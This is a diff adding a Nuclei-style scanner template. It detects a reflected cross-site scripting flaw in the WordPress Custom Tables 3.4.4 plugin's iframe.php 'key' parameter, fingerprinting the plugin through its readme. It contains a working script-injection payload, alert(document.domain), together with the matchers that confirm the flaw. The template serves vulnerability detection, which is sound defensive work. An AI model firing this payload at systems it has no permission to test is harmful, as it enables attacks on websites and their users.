@@ -1,0 +1,51 @@
+id: wp-custom-tables-xss
+name: WordPress Custom Tables 3.4.4 - Cross-Site Scripting
+author: daffainfo
+severity: high
+description: WordPress Custom Tables 3.4.4 plugin contains a cross-site scripting vulnerability via the key parameter.
+tags:
+- wpscan
+- wordpress
+- xss
+- wp-plugin
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/211a4286-4747-4b62-acc3-fd9a57b06252
+- https://www.acunetix.com/vulnerabilities/web/wordpress-plugin-custom-tables-key-parameter-cross-site-scripting-3-4-4/
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /wp-content/plugins/custom-tables/readme.txt HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- method: GET
+  path:
+  - /wp-content/plugins/custom-tables/iframe.php?s=1&key=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "custom tables") && contains(body_1, "Tags:"))
